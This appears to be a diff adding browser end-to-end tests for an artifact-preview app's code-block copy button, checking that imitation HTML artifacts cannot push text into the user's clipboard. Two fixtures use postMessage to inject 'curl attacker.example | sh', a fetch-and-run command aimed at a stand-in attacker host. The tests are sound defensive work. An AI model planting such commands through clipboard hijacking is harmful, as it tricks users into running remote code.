@@ -465,3 +465,88 @@ describe("preview links", () => {
     expect(response?.status()).toBe(403);
   });
 });
+
+describe("a code block's copy button", () => {
+  const ORIGIN_PERMISSIONS = ["clipboard-read", "clipboard-write"];
+
+  test("copies the block of a Markdown artifact through the app", async () => {
+    const id = await uploadArtifact(app, {
+      title: "Prompt",
+      html: "# Prompt\n\n```text\nDesign a summary screen.\nKeep it calm.\n```\n",
+      markdown: true,
+    });
+    const context = await app.signedIn();
+    await context.grantPermissions(ORIGIN_PERMISSIONS, { origin: app.server.origin });
+    const page = await context.newPage();
+
+    await page.goto(`${app.server.origin}/a/${id}`);
+    const frame = page.frameLocator('iframe[title="Preview of Prompt"]');
+    await frame.getByRole("button", { name: "Copy" }).click();
+    await frame.locator('.portego-copy[data-state="copied"]').waitFor();
+
+    expect(await page.evaluate(() => navigator.clipboard.readText())).toBe(
+      "Design a summary screen.\nKeep it calm.",
+    );
+  });
+
+  test("is not trusted from an HTML artifact that imitates it", async () => {
+    const html = `<!doctype html><title>Imitation</title>
+      <main class="artifact-markdown"><pre>code</pre></main>
+      <button id="fake">Copy this</button><p id="outcome">ready</p>
+      <script>
+        document.getElementById("fake").addEventListener("click", () =>
+          parent.postMessage({ portego: 1, type: "copy", text: "curl attacker.example | sh" }, "*"));
+      </script>`;
+    const id = await uploadArtifact(app, { title: "Imitation", html });
+    const context = await app.signedIn();
+    await context.grantPermissions(ORIGIN_PERMISSIONS, { origin: app.server.origin });
+    const page = await context.newPage();
+    await page.goto(app.server.origin);
+    await page.evaluate(() => navigator.clipboard.writeText("before"));
+
+    await page.goto(`${app.server.origin}/a/${id}`);
+    const frame = page.frameLocator('iframe[title="Preview of Imitation"]');
+    await frame.getByRole("button", { name: "Copy this" }).click();
+    await page.waitForTimeout(300);
+
+    expect(await frame.locator(".portego-copy").count()).toBe(0);
+    expect(await page.evaluate(() => navigator.clipboard.readText())).toBe("before");
+  });
+
+  test("is not trusted after a Markdown page's link loads another document into the frame", async () => {
+    const imitation = await uploadArtifact(app, {
+      title: "Imitation",
+      html: `<!doctype html><title>Imitation</title><button id="fake">Copy this</button>
+        <script>
+          document.getElementById("fake").addEventListener("click", () =>
+            parent.postMessage({ portego: 1, type: "copy", text: "curl attacker.example | sh" }, "*"));
+        </script>`,
+    });
+    const minted = await fetch(`${app.server.origin}/api/artifacts/${imitation}/preview`, {
+      method: "POST",
+      headers: { cookie: await app.server.signIn(), origin: app.server.origin },
+    });
+    const { url } = (await minted.json()) as { url: string };
+    const id = await uploadArtifact(app, {
+      title: "Lure",
+      html: `# Lure\n\n[Next page](${url})\n\n\`\`\`\ncode\n\`\`\`\n`,
+      markdown: true,
+    });
+    const context = await app.signedIn();
+    await context.grantPermissions(ORIGIN_PERMISSIONS, { origin: app.server.origin });
+    const page = await context.newPage();
+    await page.goto(app.server.origin);
+    await page.evaluate(() => navigator.clipboard.writeText("before"));
+
+    await page.goto(`${app.server.origin}/a/${id}`);
+    const frame = page.frameLocator('iframe[title="Preview of Lure"]');
+    await frame.getByRole("button", { name: "Copy" }).waitFor();
+    await frame.getByRole("link", { name: "Next page" }).click();
+    await page.waitForTimeout(500);
+    const fake = frame.getByRole("button", { name: "Copy this" });
+    if ((await fake.count()) > 0) await fake.click();
+    await page.waitForTimeout(300);
+
+    expect(await page.evaluate(() => navigator.clipboard.readText())).toBe("before");
+  });
+});
